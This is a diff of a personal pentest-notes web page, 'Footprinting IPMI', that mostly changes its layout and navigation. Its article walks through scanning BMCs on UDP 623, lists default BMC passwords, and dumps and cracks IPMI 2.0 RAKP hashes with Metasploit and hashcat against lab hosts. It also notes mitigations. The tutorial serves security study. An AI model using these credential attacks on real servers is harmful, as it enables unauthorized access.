@@ -25,6 +25,8 @@
   <meta name="author" content="Aymane Elouafi">
   <meta name="robots" content="index, follow, max-image-preview:large">
   <meta name="google-site-verification" content="P6WC3YGSehH9r2o-Lon_-tKZGpFiOWJjHD41vtJqLsk">
+  <meta name="theme-color" content="#faf9f6">
+  <meta name="color-scheme" content="light">
   <link rel="canonical" href="https://aymaneelouafi.me/ipmi.html">
   <link rel="icon" href="/favicon.ico" sizes="48x48">
   <link rel="icon" href="/favicon.svg" type="image/svg+xml">
@@ -104,155 +106,155 @@
 
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/style.css?v=f8c0f41403">
-  <script defer src="/menu.js?v=f8c0f41403"></script>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/style.css?v=62364b4f85">
+  <script defer src="/menu.js?v=62364b4f85"></script>
 </head>
-<body>
-  <div class="aurora" aria-hidden="true"><span class="b1"></span><span class="b2"></span><span class="b3"></span></div>
-  <div class="topbar">
-    <button class="menu-toggle" aria-label="Open menu" aria-expanded="false">☰ menu</button>
-    <a class="topbar-home" href="/">~/aymane</a>
-  </div>
-  <div class="backdrop" id="backdrop"></div>
-  <aside class="sidebar" id="sidebar">
-    <div class="sidebar-inner">
-      <p class="sidebar-title">// methodology &amp; notes</p>
-    <details class="nav-phase nav-live" open>
-      <summary><span class="nav-num"><i class="live-dot" aria-hidden="true"></i></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-network.html">Enterprise Network Lab</a></li>
-          <li><a href="recon-agent.html">AI Pentest Agent</a></li>
-          <li><a href="api-attack-detection.html">Web API Attack Detection with AI</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">1</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
-        <div class="nav-section">
-          <span class="nav-sec-title">Host Discovery &amp; Port Scanning</span>
-          <ul>
-            <li><a href="nmap.html">Network Enumeration with Nmap</a></li>
-          </ul>
-        </div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Service Enumeration / Footprinting</span>
-          <ul>
-            <li><a href="nfs.html">Footprinting NFS</a></li>
-            <li><a href="ftp.html">Footprinting FTP</a></li>
-            <li><a href="dns.html">Footprinting DNS</a></li>
-            <li><a href="smtp.html">Footprinting SMTP</a></li>
-            <li><a href="imap-pop3.html">Footprinting IMAP / POP3</a></li>
-            <li><a href="snmp.html">Footprinting SNMP</a></li>
-            <li><a href="mysql.html">Footprinting MySQL</a></li>
-            <li><a href="mssql.html">Footprinting MSSQL</a></li>
-            <li><a href="oracle-tns.html">Footprinting Oracle TNS</a></li>
-            <li><a href="ipmi.html" class="current">Footprinting IPMI</a></li>
-            <li><a href="windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
-            <li><a href="linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Recon<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">2</span><span class="nav-label">Vulnerability Assessment</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Known Vulnerabilities (version → CVE)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Vulnerabilities<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Misconfigurations &amp; Default Credentials<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">3</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Service / Network Exploitation<em>soon</em></span></div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Web Exploitation</span>
-          <ul>
-            <li><a href="wordpress.html">Hacking WordPress</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Password Attacks<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">4</span><span class="nav-label">Post-Exploitation</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Local Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Privilege Escalation (Linux / Windows)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Looting &amp; Credential Hunting<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">5</span><span class="nav-label">Lateral Movement</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Pivoting &amp; Tunneling<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Credential Reuse &amp; Pass-the-Hash<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">6</span><span class="nav-label">Active Directory</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Attacks<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Domain Dominance &amp; Lateral Movement<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase nav-projects">
-      <summary><span class="nav-num">▣</span><span class="nav-label">Projects</span><span class="nav-count">4</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
-          <li><a href="cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
-          <li><a href="proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
-          <li><a href="proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase nav-walk">
-      <summary><span class="nav-num">★</span><span class="nav-label">HTB Walkthroughs</span><span class="nav-count">1</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="cap.html">Cap - HTB Walkthrough</a></li>
-        </ul>
-      </div>
-    </details>
+<body class="page-doc">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="site-header-inner">
+      <button class="menu-toggle" type="button" aria-controls="sidebar" aria-expanded="false" aria-label="Open the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M3 5.5h14M3 10h14M3 14.5h14" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+      <a class="brand" href="/"><svg class="brand-mark" viewBox="0 0 100 100" aria-hidden="true"><rect width="100" height="100" rx="22"/><path d="M29 79 L50 21 L71 79 M37.5 60 L62.5 60"/></svg><span>Aymane Elouafi</span></a>
+      <nav class="site-nav" aria-label="Main">
+        <a href="/#projects">Projects</a>
+        <a href="/#notes">Notes</a>
+        <a class="ext" href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a class="ext" href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+      </nav>
     </div>
+  </header>
+  <div class="doc-shell">
+  <aside class="sidebar" id="sidebar" aria-label="Notes">
+    <div class="sidebar-head">
+      <span>Notes</span>
+      <button class="sidebar-close" type="button" aria-label="Close the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M5 5l10 10M15 5L5 15" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+    </div>
+    <nav class="sidebar-inner" aria-label="All notes">
+      <details class="nav-group nav-live" open>
+        <summary><span class="nav-num"><span class="live-dot" aria-hidden="true"></span></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
+        <ul>
+          <li><a href="/enterprise-network.html">Enterprise Network Lab</a></li>
+          <li><a href="/recon-agent.html">AI Pentest Agent</a></li>
+          <li><a href="/api-attack-detection.html">Web API Attack Detection with AI</a></li>
+        </ul>
+      </details>
+      <p class="nav-title">Methodology</p>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">01</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
+        <p class="nav-sec">Host Discovery &amp; Port Scanning</p>
+        <ul>
+          <li><a href="/nmap.html">Network Enumeration with Nmap</a></li>
+        </ul>
+        <p class="nav-sec">Service Enumeration / Footprinting</p>
+        <ul>
+          <li><a href="/nfs.html">NFS</a></li>
+          <li><a href="/ftp.html">FTP</a></li>
+          <li><a href="/dns.html">DNS</a></li>
+          <li><a href="/smtp.html">SMTP</a></li>
+          <li><a href="/imap-pop3.html">IMAP / POP3</a></li>
+          <li><a href="/snmp.html">SNMP</a></li>
+          <li><a href="/mysql.html">MySQL</a></li>
+          <li><a href="/mssql.html">MSSQL</a></li>
+          <li><a href="/oracle-tns.html">Oracle TNS</a></li>
+          <li><a href="/ipmi.html" aria-current="page">IPMI</a></li>
+          <li><a href="/windows-remote-management.html">Windows Remote Management (RDP, WinRM, WMI)</a></li>
+          <li><a href="/linux-remote-management.html">Linux Remote Management (SSH, Rsync, R-Services)</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">02</span><span class="nav-label">Vulnerability Assessment</span><span class="nav-soon">soon</span></div>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">03</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
+        <p class="nav-sec">Web Exploitation</p>
+        <ul>
+          <li><a href="/wordpress.html">Hacking WordPress</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">04</span><span class="nav-label">Post-Exploitation</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">05</span><span class="nav-label">Lateral Movement</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">06</span><span class="nav-label">Active Directory</span><span class="nav-soon">soon</span></div>
+      <p class="nav-title">More</p>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Project write-ups</span><span class="nav-count">4</span></summary>
+        <ul>
+          <li><a href="/enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
+          <li><a href="/cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
+          <li><a href="/proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
+          <li><a href="/proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
+        </ul>
+      </details>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Walkthroughs</span><span class="nav-count">1</span></summary>
+        <ul>
+          <li><a href="/cap.html">Cap - HTB Walkthrough</a></li>
+        </ul>
+      </details>
+    </nav>
   </aside>
-  <main class="container post">
-
-    <a class="back" href="/">← cd ..</a>
-
-    <span class="series-label">Footprinting Services</span>
-    <h1>Footprinting IPMI</h1>
-    <p class="post-meta">2026-10-28 · #htb #footprinting #ipmi #bmc #ilo #idrac #hashcat #enumeration</p>
-
-    <input id="post-search" class="search post-search" type="text"
-           placeholder="search in this post...  (Enter = next, Shift+Enter = previous, Esc = clear)"
-           autocomplete="off">
-    <p id="post-search-count" class="search-count" hidden></p>
-
-  <details class="cheatsheet">
-    <summary><span class="arrow">&#9656;</span> Cheat sheet &mdash; useful commands</summary>
-    <div class="cheat-body">
-      <div class="cheat-row">
-        <code>nmap -sU --script ipmi-version -p 623 &lt;target&gt;</code>
-        <span>Fingerprint IPMI version</span>
-      </div>
-      <div class="cheat-row">
-        <code>msf&gt; use auxiliary/scanner/ipmi/ipmi_version</code>
-        <span>Metasploit IPMI version scan</span>
-      </div>
-      <div class="cheat-row">
-        <code>msf&gt; use auxiliary/scanner/ipmi/ipmi_dumphashes</code>
-        <span>Dump IPMI 2.0 RAKP password hashes</span>
-      </div>
-      <div class="cheat-row">
-        <code>hashcat -m 7300 ipmi.txt /usr/share/wordlists/rockyou.txt</code>
-        <span>Crack IPMI hashes offline</span>
-      </div>
-      <div class="cheat-row">
-        <code>hashcat -m 7300 ipmi.txt -a 3 ?1?1?1?1?1?1?1?1 -1 ?d?u</code>
-        <span>HP iLO default 8-char mask attack</span>
-      </div>
-    </div>
-  </details>
-
-
-
-    <article id="content">
-<p><strong>What IPMI is</strong></p>
+  <div class="backdrop" id="backdrop" hidden></div>
+    <main id="main" class="doc">
+      <header class="doc-head">
+        <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a><span aria-hidden="true">/</span><a href="/#notes">Notes</a><span aria-hidden="true">/</span><span>Footprinting Services</span></nav>
+        <h1>Footprinting IPMI</h1>
+        <p class="doc-dek">What IPMI/BMCs are, scanning UDP 623 with Nmap and Metasploit, default BMC credentials, and dumping + cracking IPMI 2.0 RAKP password hashes with Hashcat.</p>
+        <p class="doc-meta"><time datetime="2026-10-28">28 Oct 2026</time><span>7 min read</span><span>Part 10 of 12 in Footprinting Services</span></p>
+      </header>
+      <aside class="doc-rail" aria-label="On this page">
+        <details class="toc" open>
+          <summary>On this page</summary>
+          <div class="toc-search">
+            <svg viewBox="0 0 20 20" width="16" height="16" aria-hidden="true"><circle cx="8.5" cy="8.5" r="5.5" fill="none" stroke="currentColor" stroke-width="1.6"/><path d="M13 13l4 4" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg>
+            <input id="post-search" type="search" placeholder="Find in this note" aria-label="Find in this note" autocomplete="off">
+            <p id="post-search-count" class="search-count" aria-live="polite" hidden></p>
+          </div>
+          <ol class="toc-list">
+            <li class="toc-l3"><a href="#what-ipmi-is">What IPMI is</a></li>
+            <li class="toc-l3"><a href="#typical-uses-3-main-ones">Typical uses (3 main ones)</a></li>
+            <li class="toc-l3"><a href="#what-it-monitors-when-not-doing-the-above">What it monitors when not doing the above</a></li>
+            <li class="toc-l3"><a href="#power-connection-requirement">Power/connection requirement</a></li>
+            <li class="toc-l3"><a href="#background">Background</a></li>
+            <li class="toc-l3"><a href="#required-components">Required components</a></li>
+            <li class="toc-l2"><a href="#footprinting-the-service">Footprinting the Service</a></li>
+            <li class="toc-l3"><a href="#nmap">Nmap</a></li>
+            <li class="toc-l3"><a href="#metasploit-version-scan">Metasploit Version Scan</a></li>
+            <li class="toc-l2"><a href="#dangerous-settings">Dangerous Settings</a></li>
+            <li class="toc-l3"><a href="#metasploit-dumping-hashes">Metasploit Dumping Hashes</a></li>
+          </ol>
+        </details>
+      </aside>
+      <div class="doc-body">
+      <details class="cheatsheet" open>
+        <summary><h2>Quick reference</h2><span class="cheat-count">5 commands</span></summary>
+        <div class="cheat-body">
+          <div class="cheat-row">
+            <code>nmap -sU --script ipmi-version -p 623 &lt;target&gt;</code>
+            <span class="cheat-desc">Fingerprint IPMI version</span>
+            <button class="copy-btn" type="button" data-copy="nmap -sU --script ipmi-version -p 623 &lt;target&gt;" aria-label="Copy: nmap -sU --script ipmi-version -p 623 &lt;target&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>msf&gt; use auxiliary/scanner/ipmi/ipmi_version</code>
+            <span class="cheat-desc">Metasploit IPMI version scan</span>
+            <button class="copy-btn" type="button" data-copy="msf&gt; use auxiliary/scanner/ipmi/ipmi_version" aria-label="Copy: msf&gt; use auxiliary/scanner/ipmi/ipmi_version">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>msf&gt; use auxiliary/scanner/ipmi/ipmi_dumphashes</code>
+            <span class="cheat-desc">Dump IPMI 2.0 RAKP password hashes</span>
+            <button class="copy-btn" type="button" data-copy="msf&gt; use auxiliary/scanner/ipmi/ipmi_dumphashes" aria-label="Copy: msf&gt; use auxiliary/scanner/ipmi/ipmi_dumphashes">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>hashcat -m 7300 ipmi.txt /usr/share/wordlists/rockyou.txt</code>
+            <span class="cheat-desc">Crack IPMI hashes offline</span>
+            <button class="copy-btn" type="button" data-copy="hashcat -m 7300 ipmi.txt /usr/share/wordlists/rockyou.txt" aria-label="Copy: hashcat -m 7300 ipmi.txt /usr/share/wordlists/rockyou.txt">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>hashcat -m 7300 ipmi.txt -a 3 ?1?1?1?1?1?1?1?1 -1 ?d?u</code>
+            <span class="cheat-desc">HP iLO default 8-char mask attack</span>
+            <button class="copy-btn" type="button" data-copy="hashcat -m 7300 ipmi.txt -a 3 ?1?1?1?1?1?1?1?1 -1 ?d?u" aria-label="Copy: hashcat -m 7300 ipmi.txt -a 3 ?1?1?1?1?1?1?1?1 -1 ?d?u">Copy</button>
+          </div>
+        </div>
+      </details>
+        <article id="content" class="prose">
+<h3 id="what-ipmi-is">What IPMI is<a class="anchor" href="#what-ipmi-is" aria-label="Link to this section">#</a></h3>
 <ul>
 <li><strong>IPMI (Intelligent Platform Management Interface)</strong> = a standardized set of specs for <strong>hardware-based host management</strong> (managing/monitoring systems).</li>
 <li>Runs as an <strong>autonomous subsystem</strong>, independent of the host&#39;s BIOS, CPU, firmware, and operating system.</li>
@@ -260,28 +262,28 @@
 <li>Works over a <strong>direct network connection to the hardware</strong> — no OS login/shell needed.</li>
 <li>Can do <strong>remote upgrades</strong> without physical access to the host.</li>
 </ul>
-<p><strong>Typical uses (3 main ones)</strong></p>
+<h3 id="typical-uses-3-main-ones">Typical uses (3 main ones)<a class="anchor" href="#typical-uses-3-main-ones" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>Before the OS boots → modify <strong>BIOS settings</strong>.</li>
 <li>When the host is <strong>fully powered down</strong>.</li>
 <li>Accessing a host <strong>after a system failure</strong>.</li>
 </ul>
-<p><strong>What it monitors when not doing the above</strong></p>
+<h3 id="what-it-monitors-when-not-doing-the-above">What it monitors when not doing the above<a class="anchor" href="#what-it-monitors-when-not-doing-the-above" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>System temperature, voltage, fan status, power supplies.</li>
 <li>Querying inventory info, reviewing hardware logs.</li>
 <li>Alerting via <strong>SNMP</strong>.</li>
 </ul>
-<p><strong>Power/connection requirement</strong></p>
+<h3 id="power-connection-requirement">Power/connection requirement<a class="anchor" href="#power-connection-requirement" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>The host can be off, but the <strong>IPMI module itself needs a power source and a LAN connection</strong> to work.</li>
 </ul>
-<p><strong>Background</strong></p>
+<h3 id="background">Background<a class="anchor" href="#background" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>First published by <strong>Intel in 1998</strong>; now supported by <strong>200+ vendors</strong> (Cisco, Dell, HP, Supermicro, Intel, etc.).</li>
 <li><strong>IPMI version 2.0</strong> supports administration via <strong>serial over LAN</strong> (view serial console output in-band).</li>
 </ul>
-<p><strong>Required components</strong></p>
+<h3 id="required-components">Required components<a class="anchor" href="#required-components" aria-label="Link to this section">#</a></h3>
 <ul>
 <li><strong>BMC (Baseboard Management Controller)</strong> — the micro-controller; the essential core of IPMI.</li>
 <li><strong>ICMB (Intelligent Chassis Management Bus)</strong> — interface for communication <strong>between chassis</strong>.</li>
@@ -289,10 +291,10 @@
 <li><strong>IPMI Memory</strong> — stores the system event log, repository store data, etc.</li>
 <li><strong>Communications Interfaces</strong> — local system interfaces, serial &amp; LAN interfaces, ICMB, and PCI Management Bus.</li>
 </ul>
-<h2>Footprinting the Service</h2>
+<h2 id="footprinting-the-service">Footprinting the Service<a class="anchor" href="#footprinting-the-service" aria-label="Link to this section">#</a></h2>
 <p>IPMI communicates over port <strong>623 UDP</strong>. Systems that use the IPMI protocol are called <strong>Baseboard Management Controllers (BMCs)</strong>. BMCs are typically implemented as embedded ARM systems running Linux, and connected directly to the host&#39;s motherboard. BMCs are built into many motherboards but can also be added to a system as a PCI card. Most servers either come with a BMC or support adding a BMC. The most common BMCs we often see during internal penetration tests are HP iLO, Dell DRAC, and Supermicro IPMI. If we can access a BMC during an assessment, we would gain full access to the host motherboard and be able to monitor, reboot, power off, or even reinstall the host operating system. Gaining access to a BMC is nearly equivalent to physical access to a system. Many BMCs (including HP iLO, Dell DRAC, and Supermicro IPMI) expose a web-based management console, some sort of command-line remote access protocol such as Telnet or SSH, and the port 623 UDP, which, again, is for the IPMI network protocol. Below is a sample Nmap scan using the Nmap <a href="https://nmap.org/nsedoc/scripts/ipmi-version.html">ipmi-version</a> NSE script to footprint the service.</p>
-<h3>Nmap</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo nmap -sU --script ipmi-version -p 623 ilo.inlanfreight.local
+<h3 id="nmap">Nmap<a class="anchor" href="#nmap" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo nmap -sU --script ipmi-version -p 623 ilo.inlanfreight.local</span>
 
 Starting Nmap 7.92 ( https://nmap.org ) at 2021-11-04 21:48 GMT
 Nmap scan report for ilo.inlanfreight.local (172.16.2.2)
@@ -309,12 +311,12 @@ PORT    STATE SERVICE
 MAC Address: 14:03:DC:674:18:6A (Hewlett Packard Enterprise)
 
 Nmap done: 1 IP address (1 host up) scanned in 0.46 seconds
-</code></pre>
+</code></pre></div>
 <p>Here, we can see that the IPMI protocol is indeed listening on port 623, and Nmap has fingerprinted version 2.0 of the protocol. We can also use the Metasploit scanner module <a href="https://www.rapid7.com/db/modules/auxiliary/scanner/ipmi/ipmi_version/">IPMI Information Discovery</a> (<code>auxiliary/scanner/ipmi/ipmi_version</code>).</p>
-<h3>Metasploit Version Scan</h3>
-<pre><code class="language-shell">msf6 &gt; use auxiliary/scanner/ipmi/ipmi_version 
-msf6 auxiliary(scanner/ipmi/ipmi_version) &gt; set rhosts 10.129.42.195
-msf6 auxiliary(scanner/ipmi/ipmi_version) &gt; show options 
+<h3 id="metasploit-version-scan">Metasploit Version Scan<a class="anchor" href="#metasploit-version-scan" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">msf6 &gt;</span><span class="tok-cmd"> use auxiliary/scanner/ipmi/ipmi_version </span>
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_version) &gt;</span><span class="tok-cmd"> set rhosts 10.129.42.195</span>
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_version) &gt;</span><span class="tok-cmd"> show options </span>
 
 Module options (auxiliary/scanner/ipmi/ipmi_version):
 
@@ -326,15 +328,15 @@ Module options (auxiliary/scanner/ipmi/ipmi_version):
    THREADS    10               yes       The number of concurrent threads
 
 
-msf6 auxiliary(scanner/ipmi/ipmi_version) &gt; run
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_version) &gt;</span><span class="tok-cmd"> run</span>
 
 [*] Sending IPMI requests to 10.129.42.195-&gt;10.129.42.195 (1 hosts)
 [+] 10.129.42.195:623 - IPMI - IPMI-2.0 UserAuth(auth_msg, auth_user, non_null_user) PassAuth(password, md5, md2, null) Level(1.5, 2.0) 
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
-</code></pre>
+</code></pre></div>
 <p>During internal penetration tests, we often find BMCs where the administrators have not changed the default password. Some unique default passwords to keep in our cheatsheets include:</p>
-<table>
+<div class="table-wrap"><table>
 <thead>
 <tr>
 <th>Product</th>
@@ -357,23 +359,23 @@ msf6 auxiliary(scanner/ipmi/ipmi_version) &gt; run
 <td>ADMIN</td>
 <td>ADMIN</td>
 </tr>
-</tbody></table>
+</tbody></table></div>
 <p>It is also essential to try out known default passwords for ANY services that we discover, as these are often left unchanged and can lead to quick wins. When dealing with BMCs, these default passwords may gain us access to the web console or even command line access via SSH or Telnet.</p>
-<h2>Dangerous Settings</h2>
+<h2 id="dangerous-settings">Dangerous Settings<a class="anchor" href="#dangerous-settings" aria-label="Link to this section">#</a></h2>
 <p>If default credentials do not work to access a BMC, we can turn to a <a href="https://web.archive.org/web/20260421071724/http://fish2.com/ipmi/remote-pw-cracking.html">flaw</a> in the RAKP protocol in IPMI 2.0. During the authentication process, the server sends a salted SHA1 or MD5 hash of the user&#39;s password to the client before authentication takes place. This can be leveraged to obtain the password hash for ANY valid user account on the BMC. These password hashes can then be cracked offline using a dictionary attack using <code>Hashcat</code> mode <code>7300</code>. In the event of an HP iLO using a factory default password, we can use this Hashcat mask attack command <code>hashcat -m 7300 ipmi.txt -a 3 ?1?1?1?1?1?1?1?1 -1 ?d?u</code> which tries all combinations of upper case letters and numbers for an eight-character password.</p>
-<pre><code class="language-shell">┌─[aymane@parrot]─[~]
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-shell">┌─[aymane@parrot]─[~]
 └──╼ $hashcat -m 7300 b20a936282050000992f4911d3567c4123e46c4bf5d2cc9e2fcbbb81974a4d9369e373925e41a065a123456789abcdefa123456789abcdef140561646d696e:e5d4c37005757f9ee9722a07f5c508d8f34b8848 /usr/share/wordlists/rockyou.txt
 
 [...]
 
 b20a936282050000992f4911d3567c4123e46c4bf5d2cc9e2fcbbb81974a4d9369e373925e41a065a123456789abcdefa123456789abcdef140561646d696e:e5d4c37005757f9ee9722a07f5c508d8f34b8848:trinity
-</code></pre>
+</code></pre></div>
 <p>There is no direct &quot;fix&quot; to this issue because the flaw is a critical component of the IPMI specification. Clients can opt for very long, difficult to crack passwords or implement network segmentation rules to restrict the direct access to the BMCs. It is important to not overlook IPMI during internal penetration tests (we see it during most assessments) because not only can we often gain access to the BMC web console, which is a high-risk finding, but we have seen environments where a unique (but crackable) password is set that is later re-used across other systems. On one such penetration test, we obtained an IPMI hash, cracked it offline using Hashcat, and were able to SSH into many critical servers in the environment as the root user and gain access to web management consoles for various network monitoring tools.</p>
 <p>To retrieve IPMI hashes, we can use the Metasploit <a href="https://www.rapid7.com/db/modules/auxiliary/scanner/ipmi/ipmi_dumphashes/">IPMI 2.0 RAKP Remote SHA1 Password Hash Retrieval</a> module.</p>
-<h3>Metasploit Dumping Hashes</h3>
-<pre><code class="language-shell">msf6 &gt; use auxiliary/scanner/ipmi/ipmi_dumphashes 
-msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt; set rhosts 10.129.42.195
-msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt; show options 
+<h3 id="metasploit-dumping-hashes">Metasploit Dumping Hashes<a class="anchor" href="#metasploit-dumping-hashes" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">msf6 &gt;</span><span class="tok-cmd"> use auxiliary/scanner/ipmi/ipmi_dumphashes </span>
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt;</span><span class="tok-cmd"> set rhosts 10.129.42.195</span>
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt;</span><span class="tok-cmd"> show options </span>
 
 Module options (auxiliary/scanner/ipmi/ipmi_dumphashes):
 
@@ -390,40 +392,60 @@ Module options (auxiliary/scanner/ipmi/ipmi_dumphashes):
 
 
 
-msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt; run
+<span class="tok-prompt">msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) &gt;</span><span class="tok-cmd"> run</span>
 
 [+] 10.129.42.195:623 - IPMI - Hash found: ADMIN:8e160d4802040000205ee9253b6b8dac3052c837e23faa631260719fce740d45c3139a7dd4317b9ea123456789abcdefa123456789abcdef140541444d494e:a3e82878a09daa8ae3e6c22f9080f8337fe0ed7e
 [+] 10.129.42.195:623 - IPMI - Hash for user &#39;ADMIN&#39; matches password &#39;ADMIN&#39;
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
-</code></pre>
+</code></pre></div>
 <blockquote>
 <p>Experimenting with different word lists is crucial for obtaining the password from the acquired hash.</p>
 </blockquote>
 <p>Here we can see that we have successfully obtained the password hash for the user <code>ADMIN</code>, and the tool was able to quickly crack it to reveal what appears to be a default password <code>ADMIN</code>. From here, we could attempt to log in to the BMC, or, if the password were something more unique, check for password re-use on other systems. IPMI is very common in network environments since sysadmins need to be able to access servers remotely in the event of an outage or perform certain maintenance tasks that they would traditionally have had to be physically in front of the server to complete. This ease of administration comes with the risk of exposing password hashes to anyone on the network and can lead to unauthorized access, system disruption, and even remote code execution. Checking for IPMI should be part of our internal penetration test playbook for any environment we find ourselves assessing.</p>
 
-    </article>
-
-  <nav class="series">
-    <p class="prompt">$ ls ~/series/footprinting-services</p>
-    <ul>
-      <li><a href="nfs.html">Footprinting NFS</a></li>
-      <li><a href="ftp.html">Footprinting FTP</a></li>
-      <li><a href="dns.html">Footprinting DNS</a></li>
-      <li><a href="smtp.html">Footprinting SMTP</a></li>
-      <li><a href="imap-pop3.html">Footprinting IMAP / POP3</a></li>
-      <li><a href="snmp.html">Footprinting SNMP</a></li>
-      <li><a href="mysql.html">Footprinting MySQL</a></li>
-      <li><a href="mssql.html">Footprinting MSSQL</a></li>
